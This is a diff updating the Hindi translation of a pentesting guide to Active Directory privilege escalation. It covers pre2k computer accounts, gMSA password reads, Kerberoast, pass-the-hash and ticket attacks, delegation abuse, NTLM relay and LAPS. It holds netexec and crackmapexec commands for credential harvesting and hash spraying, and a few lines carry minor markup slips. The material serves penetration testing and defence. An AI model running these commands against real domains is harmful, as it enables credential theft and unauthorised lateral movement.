-### अनुमान लगाने योग्य पहले से बने computer accounts -> gMSA password तक पहुँच
+### <span class="translation-source-anchor" id="predictable-pre-created-computer-accounts---gmsa-password-access"></span>अनुमानित किए जा सकने वाले पहले से बने कंप्यूटर खाते -> gMSA पासवर्ड तक पहुँच
 
-Legacy joins के लिए पहले से तैयार किए गए computer accounts में अनुमान लगाने योग्य initial password रह सकता है। NetExec का `pre2k` module विशिष्ट `userAccountControl` value `4128` (`WORKSTATION_TRUST_ACCOUNT | PASSWD_NOTREQD`) पहचानता है और computer name के पहले 14 lowercase characters—अंतिम `$` के बिना—का इस्तेमाल करके Kerberos TGT पाने की कोशिश करता है। इस UAC value को संभावित candidates चुनने के लिए इस्तेमाल करें; सिर्फ़ **Pre-Windows 2000 Compatible Access** की membership को इस बात का प्रमाण न मानें कि password कमज़ोर है।<sup>[[18]](#references)[[20]](#references)</sup>
+पुराने तरीके से जॉइन करने के लिए तैयार किए गए कंप्यूटर खातों में अनुमानित शुरुआती पासवर्ड रह सकता है। NetExec का `pre2k` मॉड्यूल विशिष्ट `userAccountControl` मान `4128` (`WORKSTATION_TRUST_ACCOUNT | PASSWD_NOTREQD`) की पहचान करता है और कंप्यूटर नाम के छोटे अक्षरों वाले पहले 14 वर्णों का उपयोग करके Kerberos TGT प्राप्त करने का प्रयास करता है, जिसमें अंतिम `$` शामिल नहीं होता। इस UAC मान को संभावित उम्मीदवार चुनने के संकेत के रूप में लें; यह न मानें कि **Pre-Windows 2000 Compatible Access** की सदस्यता मात्र से पासवर्ड कमजोर साबित होता है।<sup>[[18]](#references)[[20]](#references)</sup>
 
-Candidates जाँचने और सफल TGTs सहेजने के लिए authenticated LDAP enumeration इस्तेमाल करें। `ALL=True` से जाँच default `4128` filter वाले objects से आगे तक होती है।<sup>[[18]](#references)</sup>
+उम्मीदवारों की जाँच करने और सफल TGT सहेजने के लिए प्रमाणित LDAP गणना का उपयोग करें। `ALL=True` से जाँच, डिफ़ॉल्ट `4128` फ़िल्टर वाले ऑब्जेक्ट से आगे तक होती है।<sup>[[18]](#references)</sup>
 
 ```bash
 netexec ldap dc.corp.local -u auditor -p 'Password!' -M pre2k
@@ -365,9 +365,9 @@ netexec ldap dc.corp.local -u auditor -p 'Password!' -M pre2k -o ALL=True
 netexec ldap dc.corp.local -u 'APP01$' -p app01 -k
 ```
 
-एक असफल default/NTLM bind इस finding को अमान्य **नहीं** करता: `-k`, ऐसा FQDN जो DC पर resolve होता हो, और KDC के साथ synchronized clock का इस्तेमाल करके जाँचें। सफल module runs candidate lists और acquired ccaches को `~/.nxc/modules/pre2k/` के नीचे लिखते हैं।<sup>[[18]](#references)[[20]](#references)</sup>
+डिफ़ॉल्ट/NTLM बाइंड विफल होने से यह निष्कर्ष **अमान्य नहीं** हो जाता: `-k` का उपयोग करें, ऐसा FQDN लें जो DC पर रिज़ॉल्व हो, और घड़ी को KDC के साथ सिंक्रोनाइज़ करें। मॉड्यूल के सफल रन उम्मीदवार सूचियाँ और प्राप्त ccaches को `~/.nxc/modules/pre2k/` के नीचे लिखते हैं।<sup>[[18]](#references)[[20]](#references)</sup>
 
-Computer principal को compromise करने के बाद, उसकी nested group memberships और outbound rights का पता लगाएँ। विशेष रूप से, gMSA के `msDS-GroupMSAMembership` security descriptor में नामित principals `msDS-ManagedPassword` पढ़ सकते हैं; NetExec का `--gmsa` output authorized principals दिखाता है और, जब authenticating computer अधिकृत हो, तो मौजूदा NT hash लौटाता है।<sup>[[19]](#references)[[20]](#references)</sup>
+कंप्यूटर प्रिंसिपल से समझौता करने के बाद, उसकी नेस्टेड समूह सदस्यताओं और आउटबाउंड अधिकारों का ग्राफ़ बनाएँ। विशेष रूप से, gMSA के `msDS-GroupMSAMembership` सुरक्षा डिस्क्रिप्टर में नामित प्रिंसिपल `msDS-ManagedPassword` पढ़ सकते हैं; NetExec का `--gmsa` आउटपुट अनुमत प्रिंसिपल दिखाता है और जब प्रमाणित करने वाला कंप्यूटर अधिकृत होता है, तो वर्तमान NT हैश देता है।<sup>[[19]](#references)[[20]](#references)</sup>
 
 ```bash
 # Enumerate gMSAs and their password readers with the initial user
@@ -377,36 +377,36 @@ netexec ldap dc.corp.local -u auditor -p 'Password!' --gmsa
 netexec ldap dc.corp.local -u 'APP01$' -p app01 -k --gmsa
 ```
 
-फिर recovered gMSA का मूल्यांकन किसी अन्य credential की तरह करें: local/domain group membership, logon rights, SPNs, delegation और reachable services की जाँच करें, फिर pass-the-hash आज़माएँ। यह ACL-आधारित retrieval path [Golden gMSA/dMSA](golden-dmsa-gmsa.md) से अलग है, जिसमें KDS root-key compromise के बाद managed passwords निकाले जाते हैं।<sup>[[20]](#references)</sup>
+फिर प्राप्त gMSA का मूल्यांकन किसी भी अन्य क्रेडेंशियल की तरह करें: पास-द-हैश आज़माने से पहले स्थानीय/डोमेन समूह सदस्यता, लॉगऑन अधिकार, SPN, डेलिगेशन और पहुँच योग्य सेवाओं की जाँच करें। यह ACL-आधारित पुनर्प्राप्ति मार्ग [Golden gMSA/dMSA](golden-dmsa-gmsa.md) से अलग है, जिसमें KDS रूट-की से समझौता करने के बाद प्रबंधित पासवर्ड निकाले जाते हैं।<sup>[[20]](#references)</sup>
 
-किसी computer principal का अन्य computer objects या groups पर outbound control भी हो सकता है। ऐसा principal मिलने के बाद, उसकी nested memberships और effective ACLs की अलग-अलग जाँच करें: किसी दूसरे computer object पर write right से account में बदलाव संभव हो सकता है, और group membership rights से logon role मिल सकता है। Staged-account flag, predictable naming convention या अकेला `GenericWrite` edge, अपने-आप में पूरा path साबित नहीं करता।
+किसी कंप्यूटर प्रिंसिपल का अन्य कंप्यूटर ऑब्जेक्ट या समूहों पर आउटबाउंड नियंत्रण भी हो सकता है। ऐसा कोई प्रिंसिपल प्राप्त करने के बाद, उसकी नेस्टेड सदस्यताओं और प्रभावी ACLs की अलग-अलग जाँच करें: किसी अन्य कंप्यूटर ऑब्जेक्ट पर लिखने का अधिकार खाता बदलने में सक्षम कर सकता है, और समूह सदस्यता के अधिकार किसी लॉगऑन भूमिका तक पहुँचा सकते हैं। केवल स्टेज किए गए खाते का फ़्लैग, अनुमानित नामकरण परंपरा या `GenericWrite` एज, पूरे पथ का प्रमाण नहीं है।
 
-किसी file, share या backup में `msDS-ManagedPassword` blob की readable copy होना एक अलग exposure path है: LDAP read ACL कहीं और stored copy की सुरक्षा नहीं कर सकता। इसे interpret करने से पहले पुष्टि करें कि data managed-password blob है, और इसे authorized LDAP read तथा KDS root-key derivation—दोनों से अलग समझें।
+किसी फ़ाइल, शेयर या बैकअप में `msDS-ManagedPassword` ब्लॉब की पढ़ने योग्य प्रति होना, जोखिम का एक अलग मार्ग है: LDAP रीड ACL कहीं और संग्रहीत प्रति की सुरक्षा नहीं कर सकता। इसकी व्याख्या करने से पहले पुष्टि करें कि डेटा एक मैनेज्ड-पासवर्ड ब्लॉब है, और इसे अधिकृत LDAP रीड तथा KDS रूट-की डेरिवेशन—दोनों से अलग समझें।
 
-### Kerberoast
+### <span class="translation-source-anchor" id="kerberoast"></span>केरबरोस्ट
 
-Kerberoasting में user accounts से जुड़े services द्वारा उपयोग किए जाने वाले **TGS tickets** प्राप्त करना और उनके encryption को **offline** crack करना शामिल है—यह encryption user passwords पर आधारित होता है।
+Kerberoasting में उपयोगकर्ता खातों से जुड़ी सेवाओं द्वारा इस्तेमाल किए जाने वाले **TGS टिकट** प्राप्त करना और उनके एन्क्रिप्शन को—जो उपयोगकर्ता पासवर्ड पर आधारित होता है—**ऑफ़लाइन** क्रैक करना शामिल है।
 
-इस बारे में अधिक जानकारी:
+इसके बारे में और जानें:
 
 
 {{#ref}}
 kerberoast.md
 {{#endref}}
 
-### Remote connection (RDP, SSH, FTP, Win-RM, आदि)
+### <span class="translation-source-anchor" id="remote-connection-rdp-ssh-ftp-win-rm-etc"></span>रिमोट कनेक्शन (RDP, SSH, FTP, Win-RM आदि)
 
-कुछ credentials प्राप्त करने के बाद, आप जाँच सकते हैं कि क्या आपको किसी **machine** तक access है। इसके लिए, अपने port scans के अनुसार अलग-अलग protocols के साथ कई servers से connect करने का प्रयास करने हेतु **CrackMapExec** इस्तेमाल कर सकते हैं।
+कुछ क्रेडेंशियल प्राप्त करने के बाद, आप जाँच सकते हैं कि क्या आपको किसी **मशीन** तक पहुँच है। इसके लिए, अपने पोर्ट स्कैन के अनुसार अलग-अलग प्रोटोकॉल का उपयोग करके कई सर्वरों से कनेक्ट करने की कोशिश **CrackMapExec** से कर सकते हैं।
 
-### Local Privilege Escalation
+### <span class="translation-source-anchor" id="local-privilege-escalation"></span>स्थानीय विशेषाधिकार वृद्धि
 
-यदि आपने credentials या एक regular domain user के रूप में session compromise किया है और domain की **किसी भी machine** तक access कर सकते हैं, तो **locally privileges escalate करने और credentials collect करने** का path खोजें। Local administrator privileges से memory (LSASS) और local storage (SAM) से **अन्य users के hashes dump** करना संभव हो सकता है।
+यदि आपने किसी सामान्य डोमेन उपयोगकर्ता के क्रेडेंशियल या सेशन से समझौता किया है और **डोमेन की किसी भी मशीन तक** पहुँच सकते हैं, तो **स्थानीय रूप से विशेषाधिकार बढ़ाने और क्रेडेंशियल एकत्र करने** का रास्ता खोजें। स्थानीय एडमिनिस्ट्रेटर विशेषाधिकारों से आप मेमोरी (LSASS) और स्थानीय स्टोरेज (SAM) से **अन्य उपयोगकर्ताओं के हैश डंप** कर सकते हैं।
 
-इस book में [**Windows में local privilege escalation**](../windows-local-privilege-escalation/index.html) और एक [**checklist**](../checklist-windows-privilege-escalation.md) पर पूरा page है। [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) का उपयोग करना भी न भूलें।
+इस पुस्तक में [**Windows में स्थानीय विशेषाधिकार वृद्धि**](../windows-local-privilege-escalation/index.html) पर एक पूरा पृष्ठ और एक [**चेकलिस्ट**](../checklist-windows-privilege-escalation.md) है। साथ ही, [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) का उपयोग करना न भूलें।
 
-### Current Session Tickets
+### <span class="translation-source-anchor" id="current-session-tickets"></span>मौजूदा सेशन टिकट
 
-मौजूदा user के **tickets** में ऐसे **tickets मिलने की संभावना बहुत कम है जो आपको** अनपेक्षित resources तक access की permission **दें**, लेकिन आप जाँच सकते हैं:
+इस बात की **संभावना बहुत कम** है कि मौजूदा उपयोगकर्ता में ऐसे **टिकट** मिलें जो आपको अनपेक्षित संसाधनों तक पहुँचने की **अनुमति देते हों** , लेकिन आप जाँच सकते हैं:
 
 ```bash
 ## List all tickets (if not admin, only current user tickets)
@@ -416,71 +416,71 @@ kerberoast.md
 [IO.File]::WriteAllBytes("ticket.kirbi", [Convert]::FromBase64String("<BASE64_TICKET>"))
 ```
 
-### NTLM Relay
+### <span class="translation-source-anchor" id="ntlm-relay-1"></span>NTLM रिले
 
-Domain credentials या user session के साथ, NTLM [**relay attacks**](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#relay-attack) पर दोबारा गौर करें: authenticated enumeration और coercion techniques से ऐसे relay paths सामने आ सकते हैं, जो unauthenticated reconnaissance के दौरान उपलब्ध नहीं थे।
+डोमेन क्रेडेंशियल या उपयोगकर्ता सेशन होने पर, NTLM [**रिले हमलों**](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#relay-attack) पर फिर से गौर करें: प्रमाणीकृत एन्यूमरेशन और कोएर्शन तकनीकें ऐसे रिले पथ उजागर कर सकती हैं जो बिना प्रमाणीकरण वाली टोही के दौरान उपलब्ध नहीं थे।
 
-### Computer Shares | SMB Shares में Creds ढूँढना
+### <span class="translation-source-anchor" id="looks-for-creds-in-computer-shares--smb-shares"></span>कंप्यूटर शेयरों | SMB शेयरों में क्रेडेंशियल खोजें
 
-अब जब आपके पास कुछ basic credentials हैं, तो आपको जाँचना चाहिए कि क्या आप **AD के अंदर साझा की जा रही कोई दिलचस्प files ढूँढ** सकते हैं। आप यह काम manually कर सकते हैं, लेकिन यह बहुत उबाऊ और दोहराव वाला काम है (खासकर तब, जब आपको सैकड़ों docs मिलें जिन्हें जाँचना हो)।
+अब जबकि आपके पास कुछ बुनियादी क्रेडेंशियल हैं, तो जाँचें कि क्या आप AD के भीतर साझा की जा रही कोई **दिलचस्प फ़ाइलें** **ढूँढ़** सकते हैं। आप यह काम मैन्युअल रूप से कर सकते हैं, लेकिन यह बेहद उबाऊ और दोहराव वाला काम है (और अगर आपको सैकड़ों दस्तावेज़ मिलें जिन्हें जाँचना हो, तो और भी अधिक)।
 
-[**यहाँ क्लिक करके जानें कि आप किन tools का इस्तेमाल कर सकते हैं।**](../../network-services-pentesting/pentesting-smb/index.html#domain-shared-folders-search)
+[**इस्तेमाल किए जा सकने वाले टूल जानने के लिए इस लिंक पर जाएँ।**](../../network-services-pentesting/pentesting-smb/index.html#domain-shared-folders-search)
 
-### NTLM Creds चुराना
+### <span class="translation-source-anchor" id="steal-ntlm-creds-1"></span>NTLM क्रेडेंशियल चुराएँ
 
-अगर आप **दूसरे PCs या shares तक पहुँच सकते हैं**, तो आप **files रख** सकते हैं (जैसे SCF file), जिन्हें किसी तरह access करने पर **आपके विरुद्ध NTLM authentication ट्रिगर होगा**, जिससे आप **NTLM challenge चुरा** सकेंगे और उसे crack कर सकेंगे:
+यदि आप **अन्य PCs या शेयरों तक पहुँच** सकते हैं, तो आप फ़ाइलें (जैसे SCF फ़ाइल) **रख** सकते हैं। अगर किसी तरह उन्हें एक्सेस किया गया, तो वे आपके विरुद्ध t**NTLM प्रमाणीकरण ट्रिगर** कर सकती हैं, जिससे आप क्रैक करने के लिए **चुरा** सकते हैं: **NTLM चैलेंज**
 
 
 {{#ref}}
 ../ntlm/places-to-steal-ntlm-creds.md
 {{#endref}}
 
-### CVE-2021-1675/CVE-2021-34527 PrintNightmare
+### <span class="translation-source-anchor" id="cve-2021-1675cve-2021-34527-printnightmare"></span>CVE-2021-1675/CVE-2021-34527 प्रिंटनाइटमेयर
 
-इस vulnerability से कोई भी authenticated user **domain controller को compromise** कर सकता था।
+इस भेद्यता के कारण कोई भी प्रमाणीकृत उपयोगकर्ता **डोमेन कंट्रोलर से समझौता** कर सकता था।
 
 
 {{#ref}}
 printnightmare.md
 {{#endref}}
 
-## विशेषाधिकार प्राप्त credentials/session के साथ Active Directory में Privilege escalation
+## <span class="translation-source-anchor" id="privilege-escalation-on-active-directory-with-privileged-credentialssession"></span>विशेषाधिकार प्राप्त क्रेडेंशियल/सेशन के साथ Active Directory पर विशेषाधिकार वृद्धि
 
-**नीचे दी गई techniques के लिए एक सामान्य domain user पर्याप्त नहीं है; इन attacks को करने के लिए आपको कुछ विशेष privileges/credentials की ज़रूरत है।**
+**नीचे दी गई तकनीकों के लिए सामान्य डोमेन उपयोगकर्ता पर्याप्त नहीं है; इन हमलों को अंजाम देने के लिए आपको कुछ विशेष विशेषाधिकारों/क्रेडेंशियल की आवश्यकता होगी।**
 
-### Hash extraction
+### <span class="translation-source-anchor" id="hash-extraction"></span>हैश निकालना
 
-उम्मीद है कि आप [AsRepRoast](asreproast.md), [Password Spraying](password-spraying.md), [Kerberoast](kerberoast.md), relaying सहित [Responder](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md), [EvilSSDP](../../generic-methodologies-and-resources/pentesting-network/spoofing-ssdp-and-upnp-devices.md), या [स्थानीय रूप से privileges बढ़ाकर](../windows-local-privilege-escalation/index.html) किसी **local admin** account को **compromise** कर पाए होंगे।\
-अब memory और local system से सभी hashes dump करने का समय है।\
-[**Hashes हासिल करने के अलग-अलग तरीकों के बारे में इस पेज पर पढ़ें।**](https://github.com/carlospolop/hacktricks/blob/master/windows-hardening/active-directory-methodology/broken-reference/README.md)
+उम्मीद है, आपने **किसी स्थानीय एडमिन खाते से समझौता** करने के लिए [AsRepRoast](asreproast.md), [पासवर्ड स्प्रेइंग](password-spraying.md), [Kerberoast](kerberoast.md), [Responder](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md) (रिलेइंग सहित), [EvilSSDP](../../generic-methodologies-and-resources/pentesting-network/spoofing-ssdp-and-upnp-devices.md), [स्थानीय रूप से विशेषाधिकार बढ़ाकर](../windows-local-privilege-escalation/index.html)।\
+फिर, मेमोरी और स्थानीय रूप से मौजूद सभी हैश डंप करने का समय है।\
+[**हैश प्राप्त करने के विभिन्न तरीकों के बारे में यह पृष्ठ पढ़ें।**](https://github.com/carlospolop/hacktricks/blob/master/windows-hardening/active-directory-methodology/broken-reference/README.md)
 
-### Pass the Hash
+### <span class="translation-source-anchor" id="pass-the-hash"></span>हैश पास करना
 
-**किसी user का hash मिलने के बाद**, आप उसका **impersonate** करने के लिए इसका इस्तेमाल कर सकते हैं।\
-आपको ऐसा **tool** इस्तेमाल करना होगा जो उस **hash का इस्तेमाल करके NTLM authentication** करे, **या** आप नया **sessionlogon** बनाकर उस **hash को LSASS में inject** कर सकते हैं, ताकि कोई भी **NTLM authentication होने पर उस hash का इस्तेमाल किया जाए।** यही आखिरी तरीका mimikatz इस्तेमाल करता है।\
-[**अधिक जानकारी के लिए यह पेज पढ़ें।**](../ntlm/index.html#pass-the-hash)
+**उपयोगकर्ता का हैश मिल जाने पर**, आप उसका इस्तेमाल **उसकी पहचान धारण करने** के लिए कर सकते हैं।\
+आपको ऐसे किसी **टूल** का इस्तेमाल करना होगा जो उस **हैश का उपयोग करके** **NTLM प्रमाणीकरण** **कर सके** ; **या** आप नया **sessionlogon** बना सकते हैं और उस **हैश** को **LSASS** के अंदर **इंजेक्ट** कर सकते हैं, ताकि जब भी **NTLM प्रमाणीकरण किया जाए**, उस **हैश का उपयोग हो।** mimikatz यही आख़िरी तरीका अपनाता है।\
+[**अधिक जानकारी के लिए यह पृष्ठ पढ़ें।**](../ntlm/index.html#pass-the-hash)
 
-### Over Pass the Hash/Pass the Key
+### <span class="translation-source-anchor" id="over-pass-the-hashpass-the-key"></span>ओवर पास द हैश/पास द की
 
-इस attack का उद्देश्य **user NTLM hash का इस्तेमाल करके Kerberos tickets माँगना** है, जो सामान्य Pass The Hash over NTLM protocol का विकल्प है। इसलिए, यह उन networks में विशेष रूप से **उपयोगी हो सकता है जहाँ NTLM protocol disabled है** और authentication protocol के रूप में केवल **Kerberos की अनुमति है**।
+इस हमले का उद्देश्य **Kerberos टिकटों का अनुरोध करने के लिए उपयोगकर्ता के NTLM हैश का उपयोग करना** है, जो NTLM प्रोटोकॉल पर आम तौर पर इस्तेमाल होने वाले Pass The Hash का विकल्प है। इसलिए, यह उन नेटवर्कों में खास तौर पर **उपयोगी हो सकता है जहाँ NTLM प्रोटोकॉल अक्षम है** और प्रमाणीकरण प्रोटोकॉल के रूप में केवल **Kerberos की अनुमति है**।
 
 
 {{#ref}}
 over-pass-the-hash-pass-the-key.md
 {{#endref}}
 
-### Pass the Ticket
+### <span class="translation-source-anchor" id="pass-the-ticket"></span>टिकट पास करना
 
-**Pass The Ticket (PTT)** attack method में, attackers किसी user का password या hash values चुराने के बजाय उसका **authentication ticket चुराते हैं**। फिर इस चुराए गए ticket का इस्तेमाल **user का impersonate करने** और network के अंदर resources तथा services तक unauthorized access पाने के लिए किया जाता है।
+**Pass The Ticket (PTT)** हमले की विधि में, हमलावर उपयोगकर्ता के पासवर्ड या हैश मानों के बजाय **उसका प्रमाणीकरण टिकट चुरा लेते हैं**। फिर इस चुराए गए टिकट का उपयोग **उपयोगकर्ता की पहचान धारण करने** और नेटवर्क के संसाधनों व सेवाओं तक अनधिकृत पहुँच पाने के लिए किया जाता है।
 
 
 {{#ref}}
 pass-the-ticket.md
 {{#endref}}
 
-### Credentials का दोबारा इस्तेमाल
+### <span class="translation-source-anchor" id="credentials-reuse"></span>क्रेडेंशियल का पुनः उपयोग
 
-अगर आपके पास किसी **local administrator** का **hash** या **password** है, तो आपको उससे दूसरे **PCs** पर **locally login** करने की कोशिश करनी चाहिए।
+यदि आपके पास किसी **स्थानीय व्यवस्थापका**र का **हैश** या **पासवर्ड** है, तो उसे लेकर दूसरे **PC** पर **स्थानीय रूप से लॉगिन** करने की कोशिश करें।
 
 ```bash
 # Local Auth Spray (once you found some local admin pass or hash)
@@ -489,22 +489,22 @@ crackmapexec smb --local-auth 10.10.10.10/23 -u administrator -H 10298e182387f9c
 ```
 
 > [!WARNING]
-> ध्यान दें कि यह काफी **noisy** है और **LAPS** इसे **mitigate** कर देगा।
+> ध्यान दें कि इससे काफ़ी **शोर उत्पन्न होता है** , और **LAPS** इसे **रोक सकता है**।
 
-### MSSQL Abuse & Trusted Links
+### <span class="translation-source-anchor" id="mssql-abuse--trusted-links"></span>MSSQL का दुरुपयोग और विश्वसनीय लिंक
 
-यदि किसी user के पास **access MSSQL instances** के privileges हैं, तो वह MSSQL host पर **execute commands** कर सकता है (यदि वह SA के रूप में चल रहा हो), NetNTLM **hash** **steal** कर सकता है या **relay attack** भी कर सकता है।\
-यदि कोई MSSQL instance किसी दूसरे instance द्वारा database link के ज़रिए trusted है, तो linked database पर privileges रखने वाला user इस trust relationship का **use करके दूसरे instance पर queries execute** कर सकता है। इन trusts को chain किया जा सकता है और अंततः ऐसे misconfigured database तक पहुँचा जा सकता है जहाँ user commands execute कर सकता है।\
-**Databases के बीच links forest trusts के पार भी काम करते हैं।**
+यदि किसी उपयोगकर्ता के पास **MSSQL इंस्टेंस तक पहुँचने** के विशेषाधिकार हैं, तो वह इसका उपयोग MSSQL होस्ट पर (यदि वह SA के रूप में चल रहा हो) **कमांड निष्पादित** करने, NetNTLM **हैश** **चुराने** या **रिले** **हमला** करने के लिए भी कर सकता है।\
+यदि किसी MSSQL इंस्टेंस को दूसरे इंस्टेंस ने डेटाबेस लिंक के ज़रिए विश्वसनीय माना है, तो लिंक किए गए डेटाबेस पर विशेषाधिकार रखने वाला उपयोगकर्ता **विश्वास संबंध का उपयोग करके दूसरे इंस्टेंस पर क्वेरी निष्पादित कर सकता है**। इन ट्रस्ट को आपस में जोड़ा जा सकता है और अंततः ये गलत तरीके से कॉन्फ़िगर किए गए ऐसे डेटाबेस तक पहुँच सकते हैं जहाँ उपयोगकर्ता कमांड चला सकता है।\
+**डेटाबेस के बीच लिंक फ़ॉरेस्ट ट्रस्ट के पार भी काम करते हैं।**
 
 
 {{#ref}}
 abusing-ad-mssql.md
 {{#endref}}
 
-### IT asset/deployment platforms का abuse
+### <span class="translation-source-anchor" id="it-assetdeployment-platforms-abuse"></span>आईटी एसेट/डिप्लॉयमेंट प्लेटफ़ॉर्म का दुरुपयोग
 
-Third-party inventory और deployment suites अक्सर credentials और code execution तक पहुँचने के शक्तिशाली रास्ते देते हैं। देखें:
+तीसरे पक्ष के इन्वेंट्री और डिप्लॉयमेंट सुइट अक्सर क्रेडेंशियल और कोड निष्पादन तक पहुँचने के शक्तिशाली रास्ते उजागर करते हैं। देखें:
 
 {{#ref}}
 sccm-management-point-relay-sql-policy-secrets.md
@@ -514,58 +514,58 @@ sccm-management-point-relay-sql-policy-secrets.md
 lansweeper-security.md
 {{#endref}}
 
-### Unconstrained Delegation
+### <span class="translation-source-anchor" id="unconstrained-delegation"></span>अप्रतिबंधित डेलिगेशन
 
-यदि आपको ऐसा कोई Computer object मिलता है जिसमें [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) attribute है और आपके पास उस computer पर domain privileges हैं, तो आप उस computer पर login करने वाले हर user के memory से TGTs dump कर सकते हैं।\
-इसलिए, यदि कोई **Domain Admin computer पर login करता है**, तो आप उसका TGT dump कर सकते हैं और [Pass the Ticket](pass-the-ticket.md) का use करके उसका impersonate कर सकते हैं।\
-Constrained delegation की मदद से आप **Print Server को automatically compromise** भी कर सकते हैं (उम्मीद है कि वह DC होगा)।
+यदि आपको [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) एट्रिब्यूट वाला कोई Computer ऑब्जेक्ट मिलता है और आपके पास उस कंप्यूटर पर डोमेन विशेषाधिकार हैं, तो आप कंप्यूटर पर लॉग इन करने वाले प्रत्येक उपयोगकर्ता के मेमोरी से TGT निकाल पाएँगे।\
+इसलिए, यदि कोई **डोमेन एडमिन कंप्यूटर पर लॉग इन करता है**, तो आप उसका TGT निकालकर [Pass the Ticket](pass-the-ticket.md) का उपयोग करके उसका रूप धारण कर पाएँगे।\
+कंस्ट्रेन्ड डेलिगेशन की बदौलत आप **प्रिंट सर्वर को अपने आप हैक** भी कर सकते हैं (उम्मीद है कि वह DC होगा)।
 
 
 {{#ref}}
 unconstrained-delegation.md
 {{#endref}}
 
-### Constrained Delegation
+### <span class="translation-source-anchor" id="constrained-delegation"></span>कंस्ट्रेन्ड डेलिगेशन
 
-यदि किसी user या computer को "Constrained Delegation" की अनुमति है, तो वह **computer की कुछ services access करने के लिए किसी भी user का impersonate** कर सकता है।\
-इसलिए, यदि आप इस user/computer का **hash compromise** कर लेते हैं, तो आप **कुछ services access करने के लिए किसी भी user** (यहाँ तक कि domain admins) का impersonate कर सकते हैं।
+यदि किसी उपयोगकर्ता या कंप्यूटर को "Constrained Delegation" की अनुमति है, तो वह **किसी कंप्यूटर पर कुछ सेवाओं तक पहुँचने के लिए किसी भी उपयोगकर्ता का रूप धारण कर सकता है**।\
+फिर, यदि आप इस उपयोगकर्ता/कंप्यूटर का **हैश हासिल कर लेते हैं** , तो आप कुछ सेवाओं तक पहुँचने के लिए **किसी भी उपयोगकर्ता का रूप धारण** कर पाएँगे (यहाँ तक कि डोमेन एडमिन का भी)।
 
 
 {{#ref}}
 constrained-delegation.md
 {{#endref}}
 
-### Resourced-based Constrain Delegation
+### <span class="translation-source-anchor" id="resourced-based-constrain-delegation"></span>संसाधन-आधारित कंस्ट्रेन्ड डेलिगेशन
 
-किसी remote computer के Active Directory object पर **WRITE** privilege होने से **elevated privileges** के साथ code execution प्राप्त किया जा सकता है:
+किसी दूरस्थ कंप्यूटर के Active Directory ऑब्जेक्ट पर **WRITE** विशेषाधिकार होने से **उन्नत विशेषाधिकारों** के साथ कोड निष्पादन संभव हो जाता है:
 
 
 {{#ref}}
 resource-based-constrained-delegation.md
 {{#endref}}
 
-### Permissions/ACLs Abuse
+### <span class="translation-source-anchor" id="permissionsacls-abuse"></span>अनुमतियों/ACL का दुरुपयोग
 
-Compromised user के पास कुछ domain objects पर **दिलचस्प privileges** हो सकते हैं, जिनकी मदद से आप बाद में lateral **move** कर सकते हैं या privileges **escalate** कर सकते हैं।
+हैक किए गए उपयोगकर्ता के पास कुछ डोमेन ऑब्जेक्ट पर **काम के विशेषाधिकार** हो सकते हैं, जिनकी मदद से आप बाद में पार्श्व रूप से **आगे बढ़** सकते हैं/**विशेषाधिकार बढ़ा** सकते हैं।
 
 
 {{#ref}}
 acl-persistence-abuse/
 {{#endref}}
 
-### Printer Spooler service का abuse
+### <span class="translation-source-anchor" id="printer-spooler-service-abuse"></span>प्रिंटर स्पूलर सेवा का दुरुपयोग
 
-Domain में **Spool service listening** का पता चलने पर इसका **abuse** करके **नई credentials हासिल** की जा सकती हैं और **privileges escalate** किए जा सकते हैं।
+डोमेन में **सुन रही स्पूल सेवा** का पता लगाकर उसका **दुरुपयोग** करके **नए क्रेडेंशियल हासिल** किए जा सकते हैं और **विशेषाधिकार बढ़ाए** जा सकते हैं।
 
 
 {{#ref}}
 printers-spooler-service-abuse.md
 {{#endref}}
 
-### Third-party sessions का abuse
+### <span class="translation-source-anchor" id="third-party-sessions-abuse"></span>तीसरे पक्ष के सत्रों का दुरुपयोग
 
-यदि **दूसरे users** **compromised** machine को **access** करते हैं, तो memory से **credentials gather** करना और उनका impersonate करने के लिए उनके processes में beacons **inject** करना भी संभव है।\
-आमतौर पर users RDP के ज़रिए system access करते हैं, इसलिए यहाँ third-party RDP sessions पर कुछ attacks करने का तरीका दिया गया है:
+यदि **अन्य उपयोगकर्ता** **हैक की गई** मशीन तक **पहुँचते** हैं, तो **मेमोरी से क्रेडेंशियल इकट्ठा करना** और यहाँ तक कि उनका रूप धारण करने के लिए उनकी प्रक्रियाओं में **बीकन इंजेक्ट करना** भी संभव है।\
+आमतौर पर उपयोगकर्ता RDP के ज़रिए सिस्टम तक पहुँचते हैं, इसलिए यहाँ तीसरे पक्ष के RDP सत्रों पर कुछ हमले करने का तरीका दिया गया है:
 
 
 {{#ref}}
@@ -574,57 +574,57 @@ rdp-sessions-abuse.md
 
 ### LAPS
 
-**LAPS** domain-joined computers पर **local Administrator password** को manage करने का system देता है, जिससे यह सुनिश्चित होता है कि password **randomized**, unique और बार-बार **changed** हो। ये passwords Active Directory में stored होते हैं और authorized users तक access सीमित करने के लिए ACLs का use किया जाता है। इन passwords को access करने के पर्याप्त permissions होने पर दूसरे computers तक pivot करना संभव हो जाता है।
+**LAPS** डोमेन से जुड़े कंप्यूटरों पर **स्थानीय Administrator पासवर्ड** को प्रबंधित करने की व्यवस्था देता है, जिससे यह सुनिश्चित होता है कि पासवर्ड **यादृच्छिक**, विशिष्ट और अक्सर **बदला** जाता है। ये पासवर्ड Active Directory में संग्रहीत होते हैं और इन तक पहुँच केवल अधिकृत उपयोगकर्ताओं के लिए ACL के ज़रिए नियंत्रित की जाती है। इन पासवर्ड तक पहुँचने के लिए पर्याप्त अनुमतियाँ होने पर, अन्य कंप्यूटरों तक पहुँचना संभव हो जाता है।
 
 
 {{#ref}}
 laps.md
 {{#endref}}
 
-### Certificate Theft
